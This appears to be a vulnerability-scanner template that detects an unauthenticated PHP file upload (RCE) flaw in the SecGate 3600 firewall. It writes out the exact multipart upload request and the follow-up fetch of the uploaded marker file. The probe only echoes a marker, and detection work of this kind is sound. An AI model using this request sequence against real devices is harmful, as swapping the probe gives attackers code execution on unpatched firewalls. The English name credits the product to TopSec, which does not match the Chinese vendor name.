@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-secgate-objapp-upfile-upload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/?g=obj_app_upfile"
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocSg1"
+    PostData: "--TssPocSg1
+Content-Disposition: form-data; name=\"MAX_FILE_SIZE\"
+
+10000000
+--TssPocSg1
+Content-Disposition: form-data; name=\"upfile\"; filename=\"tsconv9c2e8b.php\"
+Content-Type: text/plain
+
+<?php echo \"ts7f3a9c2e8b1d4p6\";?>
+--TssPocSg1
+Content-Disposition: form-data; name=\"submit_post\"
+
+obj_app_upfile
+--TssPocSg1
+Content-Disposition: form-data; name=\"__hash__\"
+
+0b9d6b1ab7479ab69d9f71b05e0e9445
+--TssPocSg1--
+"
+    AdditionalParams: ''
+    Remark: "未鉴权上传 PHP 探针到默认附件目录"
+    ExecuteCondition: ""
+  - Method: GET
+    Url: "/secgate/webui/attachements/tsconv9c2e8b.php"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取探针验证解析执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: 网神SecGate3600
+Lang:
+  - php
+Tags:
+  - upload
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 网神 SecGate 3600 防火墙 obj_app_upfile 任意文件上传漏洞
+    Description: |
+      网神 SecGate 3600 防火墙 /?g=obj_app_upfile 上传接口未做鉴权，且文件落盘在可解析目录 /secgate/webui/attachements/ 下，构成未授权 RCE。
+      判定依据：探测版上传仅 echo 固定标记的 PHP 文件并回取验证，两步命中才判定。
+      已知边界：上传路径自定义的部署需调整回取路径。
+    Solution: |
+      为上传接口增加鉴权；附件目录禁用脚本解析；升级官方补丁。
+  en:
+    Name: TopSec SecGate 3600 obj_app_upfile Arbitrary File Upload
+    Description: |
+      The obj_app_upfile upload endpoint requires no authentication and stores files in the script-enabled /secgate/webui/attachements/ directory, yielding unauthenticated RCE. Detection: the probe uploads a PHP file that only echoes a marker and fetches it back.
+      Known limits: adjust the fetch path for custom storage dirs.
+    Solution: |
+      Add authentication to the upload endpoint; disable script parsing in attachment dirs.
